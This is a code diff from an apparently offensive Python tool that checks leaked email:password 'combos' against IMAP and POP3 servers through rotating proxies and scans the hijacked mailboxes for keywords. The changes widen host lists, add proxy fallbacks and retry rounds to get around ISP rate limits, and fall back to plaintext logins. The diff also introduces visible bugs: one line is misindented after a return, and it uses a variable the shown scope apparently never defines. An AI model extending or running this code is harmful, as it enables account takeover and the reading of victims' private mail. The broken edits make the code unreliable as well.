@@ -16859,9 +16859,11 @@ def _kw_pop_open(email, password, hosts, proxies, trace, ins):
 
     v13.86 FIX KW-DIRECT-2: and it gets it FIRST, because the transport list is
     direct first - the proxy is the fallback, not the opening move.
+
+    v13.86 FIX KW-OPEN-1: host slice widened 2 -> 4.
     """
     deadline = time.time() + KW_POP_BUDGET
-    for host in [h for h in (hosts or []) if h][:2]:
+    for host in [h for h in (hosts or []) if h][:4]:
         for p in proxies:
             if time.time() > deadline:
                 trace("WARN", "pop", "open budget spent - giving up on POP3")
@@ -17030,30 +17032,43 @@ def _kw_scan_pure(combo, cfg, out):
         trace("ERR", "hosts", "%s: %s" % (type(e).__name__, e))
         out["state"] = KW_STATE_UNSCANNED
         return
-    imap_hosts = [h for h in (conf.get("imap") or []) if h]
+        imap_hosts = [h for h in (conf.get("imap") or []) if h]
     pop_hosts = [h for h in ((conf.get("pop") or []) + (conf.get("pop3") or [])) if h]
     pop_hosts = list(dict.fromkeys(pop_hosts))
+    # v13.86 FIX KW-OPEN-1: pin the verdict host to the front of the ladder so
+    # the base open (after a proven miss) still starts on the endpoint that
+    # already worked for this account.
+    try:
+        _pe = None
+        if isinstance(proven, dict):
+            _pe = proven.get(str(email or "").strip().lower())
+        if not isinstance(_pe, dict):
+            _pe = _kw_proven_get(email)
+        if isinstance(_pe, dict) and _pe.get("host"):
+            _ph = str(_pe["host"])
+            if str(_pe.get("proto") or "imap") == "pop":
+                pop_hosts = [_ph] + [h for h in pop_hosts if h != _ph]
+            else:
+                imap_hosts = [_ph] + [h for h in imap_hosts if h != _ph]
+    except Exception:
+        pass
     trace("INFO", "hosts", "IMAP %s | POP3 %s"
-          % (",".join(imap_hosts[:3]) or "-", ",".join(pop_hosts[:2]) or "-"))
+          % (",".join(imap_hosts[:6]) or "-", ",".join(pop_hosts[:4]) or "-"))
 
-    # v13.86 FIX KW-DIRECT-1: the transport list, not a single proxy. A dead node
-    # costs one attempt instead of the account.
-    #
-    # v13.86 FIX KW-DIRECT-2: AND DIRECT GOES FIRST. KW-DIRECT-1 still appended
-    # the proxy and then DIRECT, so every account paid a dead node's timeout
-    # before its own working transport was even reached - the same thirty
-    # unscanned accounts, only slower. DIRECT is index 0 now and the sampled
-    # proxy is the fallback behind it: the verification for these accounts had
-    # already succeeded direct, so the scan opens direct too. With proxies off or
-    # an empty pool the list is exactly [None], which is plain direct.
+    # v13.86 FIX KW-DIRECT-1 / KW-DIRECT-2 / KW-OPEN-1: DIRECT first, then up to
+    # two distinct alive proxies so a concurrent ISP limit on the cloud IP still
+    # has a second path.
     proxies = [None]
     if cfg.get("use_proxy"):
-        try:
-            _px1 = sample_alive_proxy(domain=email.split("@")[-1])
-        except Exception:
-            _px1 = None
-        if _px1:
-            proxies.append(_px1)
+        _seen = set()
+        for _ in range(2):
+            try:
+                _px1 = sample_alive_proxy(domain=email.split("@")[-1])
+            except Exception:
+                _px1 = None
+            if _px1 and _px1 not in _seen:
+                proxies.append(_px1)
+                _seen.add(_px1)
     trace("INFO", "proxy", " -> ".join(px_tag(p) if p else "direct" for p in proxies))
 
     mail = None
@@ -24152,28 +24167,21 @@ def _kw_note_proven(combo, detail):
         pass
 
 def _kw_imap_open_proven(email, password, hosts, proxies, trace, ins, proven=None):
-    """The verdict's own endpoint, then the base ladder, then plaintext 143.
+    """Verdict endpoint first (direct + proxy + retry), then base ladder, then 143.
 
-    v13.86 FIX KW-PROVEN-1: the proven endpoint is tried FIRST and once, direct,
-    on the exact port and mode the verdict used. A host that just authenticated
-    this mailbox is the shortest path there is; paying the ladder again before it
-    was the whole of the slowness.
+    v13.86 FIX KW-PROVEN-1: the proven endpoint is tried FIRST on the exact port
+    and mode the verdict used.
 
-    v13.86 FIX KW-PLAIN-1: and the base ladder is no longer the end of the road.
-    It only knows SSL 993 and STARTTLS 143, so a provider that answers "TLS not
-    supported by server" on 143 and refuses 993 is unreachable by it - and that
-    is exactly the provider shape in the report, where the verifier had already
-    logged in on 143 PLAIN. The plaintext rung runs after the base ladder, on its
-    own budget, so a host that genuinely wants TLS is still tried on TLS first
-    and only a host that has run out of TLS answers reaches it.
+    v13.86 FIX KW-PLAIN-1: plaintext 143 after the base ladder for providers that
+    refuse 993 and STARTTLS.
 
-    v13.86 FIX KW-PROVEN-3: THE SEVENTH ARGUMENT EXISTS. _kw_scan_pure() passes
-    the job's proven map after `ins`, and this signature stopped at `ins` - so
-    every scan died with "takes 6 positional arguments but 7 were given", the
-    caller marked the account UNSCANNED, and a run that had just verified 90+
-    accounts produced zero hits. The map is read FIRST, because it was copied on
-    the script thread; the session lookup is only the fallback for a job built
-    without one.
+    v13.86 FIX KW-PROVEN-3: seventh argument `proven` is required - the job map
+    from the script thread.
+
+    v13.86 FIX KW-OPEN-1: proven is no longer a single DIRECT try. ISP boxes
+    (gci/fuse/zoomtown) that had just authenticated then failed the scan open
+    under concurrent load. Proven now walks every transport in `proxies`
+    (direct first), then one short retry round, before the base ladder.
     """
     _prov = None
     try:
@@ -24189,28 +24197,52 @@ def _kw_imap_open_proven(email, password, hosts, proxies, trace, ins, proven=Non
         _prov = None
     if _prov is None:
         _prov = _kw_proven_get(email)
+
     if _prov and _prov.get("proto") == "imap":
         _host, _port = _prov["host"], int(_prov["port"])
-        _mail = None
-        try:
-            if _prov.get("mode") == "ssl":
-                _mail = ProxyIMAP4SSL(_host, _port, timeout=KW_CONNECT_TIMEOUT,
-                                      insecure=ins)
-            elif _prov.get("mode") == "starttls":
-                _mail = ProxyIMAP4(_host, _port, timeout=KW_CONNECT_TIMEOUT)
-                _mail.starttls(ssl_context=_tls_context(_host, verify=not ins))
-            else:
-                _mail = ProxyIMAP4(_host, _port, timeout=KW_CONNECT_TIMEOUT)
-            _imap_auth(_mail, email, password)
-            trace("INFO", "imap", "logged in on %s:%d (proven, direct)"
-                  % (_host, _port))
-            return _mail, ""
-        except Exception as e:
-            trace("WARN", "imap", "%s:%d proven %s"
-                  % (_host, _port, type(e).__name__))
-            if _mail is not None:
+        _mode = str(_prov.get("mode") or "ssl")
+        _transports = list(proxies) if proxies else [None]
+        if None not in _transports:
+            _transports = [None] + list(_transports)
+        for _round in (1, 2):
+            for _px in _transports:
+                _mail = None
+                _tag = "direct" if not _px else "proxy"
                 try:
-                    _mail.logout()
+                    if _mode == "ssl":
+                        _mail = ProxyIMAP4SSL(
+                            _host, _port, timeout=KW_CONNECT_TIMEOUT,
+                            proxy_str=_px, insecure=ins)
+                    elif _mode == "starttls":
+                        _mail = ProxyIMAP4(
+                            _host, _port, timeout=KW_CONNECT_TIMEOUT,
+                            proxy_str=_px)
+                        _mail.starttls(
+                            ssl_context=_tls_context(_host, verify=not ins))
+                    else:
+                        _mail = ProxyIMAP4(
+                            _host, _port, timeout=KW_CONNECT_TIMEOUT,
+                            proxy_str=_px)
+                    _imap_auth(_mail, email, password)
+                    trace("INFO", "imap",
+                          "logged in on %s:%d (proven, %s, round %d)"
+                          % (_host, _port, _tag, _round))
+                    try:
+                        _mail._kw_rung = "%d %s proven" % (_port, _mode)
+                    except Exception:
+                        pass
+                    return _mail, ""
+                except Exception as e:
+                    trace("WARN", "imap", "%s:%d proven %s r%d %s"
+                          % (_host, _port, _tag, _round, type(e).__name__))
+                    if _mail is not None:
+                        try:
+                            _mail.logout()
+                        except Exception:
+                            pass
+            if _round == 1:
+                try:
+                    time.sleep(0.6)
                 except Exception:
                     pass
 
@@ -24219,7 +24251,7 @@ def _kw_imap_open_proven(email, password, hosts, proxies, trace, ins, proven=Non
         return _mail, _note
 
     _deadline = time.time() + _KW_PLAIN_BUDGET
-    for _host in [h for h in (hosts or []) if h][:3]:
+    for _host in [h for h in (hosts or []) if h][:4]:
         for _p in (proxies or [None]):
             if time.time() > _deadline:
                 trace("WARN", "imap", "plaintext budget spent - giving up on IMAP")
@@ -24227,11 +24259,15 @@ def _kw_imap_open_proven(email, password, hosts, proxies, trace, ins, proven=Non
             _tag = "direct" if not _p else "proxy"
             _mail = None
             try:
-                _mail = ProxyIMAP4(_host, 143, timeout=KW_CONNECT_TIMEOUT,
-                                   proxy_str=_p)
+                _mail = ProxyIMAP4(
+                    _host, 143, timeout=KW_CONNECT_TIMEOUT, proxy_str=_p)
                 _imap_auth(_mail, email, password)
-                trace("INFO", "imap", "logged in on %s:143 plaintext (%s)"
-                      % (_host, _tag))
+                trace("INFO", "imap",
+                      "logged in on %s:143 plaintext (%s)" % (_host, _tag))
+                try:
+                    _mail._kw_rung = "143 plaintext"
+                except Exception:
+                    pass
                 return _mail, ""
             except Exception as e:
                 trace("WARN", "imap", "%s:143 plain %s %s"
@@ -24243,19 +24279,11 @@ def _kw_imap_open_proven(email, password, hosts, proxies, trace, ins, proven=Non
                         pass
     return None, "no IMAP host accepted the login"
 
+
 def _kw_pop_open_proven(email, password, hosts, proxies, trace, ins, proven=None):
-    """The verdict's own POP endpoint, then the base ladder, then 110.
+    """Verdict POP endpoint first (direct + proxy + retry), then base, then 110.
 
-    v13.86 FIX KW-PROVEN-1: same rule as IMAP - the endpoint that just worked is
-    tried first and once.
-
-    v13.86 FIX KW-PLAIN-1: and 110 gets a turn at all. The base opener only ever
-    builds 995, so a POP3 service on the plain port could not be reached by the
-    scan even when the verifier had just used it.
-
-    v13.86 FIX KW-PROVEN-3: and the seventh argument exists here too, for the
-    same reason - _kw_scan_pure() passes the job's proven map after `ins`, so a
-    POP3 scan raised the same TypeError and was counted as unscanned.
+    v13.86 FIX KW-OPEN-1: same as IMAP proven - not a single direct try.
     """
     _prov = None
     try:
@@ -24266,40 +24294,57 @@ def _kw_pop_open_proven(email, password, hosts, proxies, trace, ins, proven=None
                 if _port:
                     _prov = {"host": str(_p["host"]), "port": _port,
                              "proto": str(_p.get("proto") or "pop"),
-                             "mode": str(_p.get("mode") or "plain")}
+                             "mode": str(_p.get("mode") or "ssl")}
     except Exception:
         _prov = None
     if _prov is None:
         _prov = _kw_proven_get(email)
+
     if _prov and _prov.get("proto") == "pop":
         _host, _port = _prov["host"], int(_prov["port"])
-        _mail = None
-        try:
-            if _prov.get("mode") == "starttls":
-                _mail = ProxyPOP3(_host, _port, timeout=KW_CONNECT_TIMEOUT)
-                _mail.stls(context=_tls_context(_host, verify=not ins))
-            else:
-                _mail = ProxyPOP3SSL(_host, _port, timeout=KW_CONNECT_TIMEOUT,
-                                     insecure=ins)
-            if not pop3_ok(_mail.getwelcome()):
-                raise RuntimeError("POP3 invalid welcome banner")
-            if not pop3_ok(_mail.user(email.strip())):
-                raise RuntimeError("POP3 user rejected")
-            if not pop3_ok(_mail.pass_(password.strip())):
-                raise RuntimeError("POP3 password rejected")
-            trace("INFO", "pop", "logged in on %s:%d (proven, direct)"
-                  % (_host, _port))
-            try:
-                _mail._kw_rung = "%d %s" % (_port, _prov.get("mode") or "TLS")
-            except Exception:
-                pass
-            return _mail, ""
-        except Exception as e:
-            trace("WARN", "pop", "%s:%d proven %s"
-                  % (_host, _port, type(e).__name__))
-            if _mail is not None:
+        _mode = str(_prov.get("mode") or "ssl")
+        _transports = list(proxies) if proxies else [None]
+        if None not in _transports:
+            _transports = [None] + list(_transports)
+        for _round in (1, 2):
+            for _px in _transports:
+                _mail = None
+                _tag = "direct" if not _px else "proxy"
                 try:
-                    _mail.quit()
+                    if _mode == "ssl" or int(_port) == 995:
+                        _mail = ProxyPOP3SSL(
+                            _host, _port if _port else 995,
+                            timeout=KW_CONNECT_TIMEOUT,
+                            proxy_str=_px, insecure=ins)
+                    else:
+                        _mail = ProxyPOP3(
+                            _host, _port if _port else 110,
+                            timeout=KW_CONNECT_TIMEOUT, proxy_str=_px)
+                    if not pop3_ok(_mail.getwelcome()):
+                        raise RuntimeError("POP3 invalid welcome banner")
+                    if not pop3_ok(_mail.user(email.strip())):
+                        raise RuntimeError("POP3 user rejected")
+                    if not pop3_ok(_mail.pass_(password.strip())):
+                        raise RuntimeError("POP3 password rejected")
+                    trace("INFO", "pop",
+                          "logged in on %s:%d (proven, %s, round %d)"
+                          % (_host, _port, _tag, _round))
+                    try:
+                        _mail._kw_rung = "%d proven" % _port
+                    except Exception:
+                        pass
+                    return _mail, ""
+                except Exception as e:
+                    trace("WARN", "pop", "%s:%d proven %s r%d %s"
+                          % (_host, _port, _tag, _round, type(e).__name__))
+                    if _mail is not None:
+                        try:
+                            _mail.quit()
+                        except Exception:
+                            pass
+            if _round == 1:
+                try:
+                    time.sleep(0.6)
                 except Exception:
                     pass
 
@@ -24308,7 +24353,7 @@ def _kw_pop_open_proven(email, password, hosts, proxies, trace, ins, proven=None
         return _mail, _note
 
     _deadline = time.time() + _KW_PLAIN_BUDGET
-    for _host in [h for h in (hosts or []) if h][:2]:
+    for _host in [h for h in (hosts or []) if h][:4]:
         for _p in (proxies or [None]):
             if time.time() > _deadline:
                 trace("WARN", "pop", "plaintext budget spent - giving up on POP3")
@@ -24316,16 +24361,16 @@ def _kw_pop_open_proven(email, password, hosts, proxies, trace, ins, proven=None
             _tag = "direct" if not _p else "proxy"
             _mail = None
             try:
-                _mail = ProxyPOP3(_host, 110, timeout=KW_CONNECT_TIMEOUT,
-                                  proxy_str=_p)
+                _mail = ProxyPOP3(
+                    _host, 110, timeout=KW_CONNECT_TIMEOUT, proxy_str=_p)
                 if not pop3_ok(_mail.getwelcome()):
                     raise RuntimeError("POP3 invalid welcome banner")
                 if not pop3_ok(_mail.user(email.strip())):
                     raise RuntimeError("POP3 user rejected")
                 if not pop3_ok(_mail.pass_(password.strip())):
                     raise RuntimeError("POP3 password rejected")
-                trace("INFO", "pop", "logged in on %s:110 plaintext (%s)"
-                      % (_host, _tag))
+                trace("INFO", "pop",
+                      "logged in on %s:110 plaintext (%s)" % (_host, _tag))
                 try:
                     _mail._kw_rung = "110 plaintext"
                 except Exception:
@@ -24340,6 +24385,7 @@ def _kw_pop_open_proven(email, password, hosts, proxies, trace, ins, proven=None
                     except Exception:
                         pass
     return None, "no POP3 host accepted the login"
+
 
 # The install. Block 087's _kw_scan_pure() looks these two names up as globals at
 # CALL time, and this block runs before any scan can be submitted, so the wrappers
